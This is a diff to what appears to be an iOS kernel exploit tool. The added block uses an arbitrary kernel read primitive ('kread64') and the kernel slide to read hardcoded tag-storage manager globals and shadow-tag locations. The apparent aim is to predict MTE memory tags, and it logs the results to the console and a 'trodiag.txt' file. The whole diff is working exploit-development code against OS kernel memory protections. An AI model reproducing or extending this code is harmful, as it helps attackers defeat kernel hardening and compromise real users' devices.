@@ -5128,6 +5128,94 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     fflush(stdout);
     usleep(30000);
 
+    // Shadow/tag-storage probe (#146, complete identification):
+    // runtime globals of the VM MTE tag-storage manager (G1/G2
+    // allocation bounds fe0007e98010/08, addend G0 fe0007e98000,
+    // walker root fe0007e09638, cell base fe0007e0a338, bound
+    // pairs fe0007e0c080..0xb0) plus candidate shadow locations
+    // for the two plain samples. Reads only inside [G1,G2) (the
+    // mapped allocation), so no unmapped-VA carrier read is ever
+    // issued. Pin criterion (offline): one candidate+packing
+    // predicts both samples' want nibbles from current-boot PAs.
+    {
+        uint64_t sl = g_kernel_slide;
+        uint64_t G0 = sl ? kread64(0xfffffe0007e98000ULL + sl) : 0;
+        uint64_t G2 = sl ? kread64(0xfffffe0007e98008ULL + sl) : 0;
+        uint64_t G1 = sl ? kread64(0xfffffe0007e98010ULL + sl) : 0;
+        uint64_t rootV = sl ? kread64(0xfffffe0007e09638ULL + sl) : 0;
+        uint64_t cellB = sl ? kread64(0xfffffe0007e0a338ULL + sl) : 0;
+        uint64_t base2 = sl ? kread64(0xfffffe0007e0a348ULL + sl) : 0;
+        printf("[td] shG G0=%llx G1=%llx G2=%llx span=%llx root=%llx cellB=%llx base2=%llx\n",
+               (unsigned long long)G0, (unsigned long long)G1,
+               (unsigned long long)G2,
+               (unsigned long long)(G2 > G1 ? G2 - G1 : 0),
+               (unsigned long long)rootV, (unsigned long long)cellB,
+               (unsigned long long)base2);
+        fflush(stdout);
+        usleep(30000);
+        uint64_t shVal[2][3] = {{0}};
+        int shRd[2][3] = {{0}};
+        uint64_t shVa[2][3] = {{0}};
+        BOOL shOk = (G1 >> 48) == 0xffff && (G2 >> 48) == 0xffff &&
+                    G2 > G1 && (G2 - G1) < (128ULL << 30);
+        if (shOk) {
+            for (int si = 0; si < 2; si++) {
+                struct IrgSample *sp = &samples[si];
+                if (!sp->plain || !sp->pa) continue;
+                shVa[si][0] = G1 + (sp->pa >> 4);
+                shVa[si][1] = G1 + (sp->pa >> 5);
+                shVa[si][2] = G1 + (sp->pa >> 6);
+                for (int ci = 0; ci < 3; ci++) {
+                    if (shVa[si][ci] >= G1 && shVa[si][ci] < G2) {
+                        shVal[si][ci] = kread64(shVa[si][ci]);
+                        shRd[si][ci] = 1;
+                    }
+                    printf("[td] shS s=%d c=%d va=%llx rd=%d val=%llx want=%u pa=%llx\n",
+                           si, ci, (unsigned long long)shVa[si][ci],
+                           shRd[si][ci], (unsigned long long)shVal[si][ci],
+                           sp->want, (unsigned long long)sp->pa);
+                    fflush(stdout);
+                    usleep(30000);
+                }
+            }
+        }
+        {
+            NSString *docDir4b = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+            if (docDir4b) {
+                NSString *path = [docDir4b stringByAppendingPathComponent:@"trodiag.txt"];
+                FILE *tf = fopen(path.UTF8String, "a");
+                if (tf) {
+                    fprintf(tf, "shadowG G0=%llx G1=%llx G2=%llx span=%llx root=%llx cellB=%llx base2=%llx slide=%llx\n",
+                            (unsigned long long)G0, (unsigned long long)G1,
+                            (unsigned long long)G2,
+                            (unsigned long long)(G2 > G1 ? G2 - G1 : 0),
+                            (unsigned long long)rootV,
+                            (unsigned long long)cellB,
+                            (unsigned long long)base2,
+                            (unsigned long long)sl);
+                    for (int bi = 0; bi < 8; bi++) {
+                        uint64_t bv = sl ? kread64(0xfffffe0007e0c080ULL + (uint64_t)bi * 8ULL + sl) : 0;
+                        fprintf(tf, "shadowB i=%d v=%llx\n", bi,
+                                (unsigned long long)bv);
+                    }
+                    for (int si = 0; si < 2; si++) {
+                        struct IrgSample *sp = &samples[si];
+                        if (!sp->plain || !sp->pa) continue;
+                        for (int ci = 0; ci < 3; ci++) {
+                            fprintf(tf, "shadowS s=%d c=%d va=%llx rd=%d val=%llx want=%u pa=%llx elem=%llx\n",
+                                    si, ci, (unsigned long long)shVa[si][ci],
+                                    shRd[si][ci],
+                                    (unsigned long long)shVal[si][ci],
+                                    sp->want, (unsigned long long)sp->pa,
+                                    (unsigned long long)sp->elemCanon);
+                        }
+                    }
+                    fclose(tf);
+                }
+            }
+        }
+    }
+
     // cfgOff field diagnostic (scan found 0 near-misses):
     // raw stored value, de-offset candidate, PA page offset and
     // alignment residual vs threads-zone geometry.
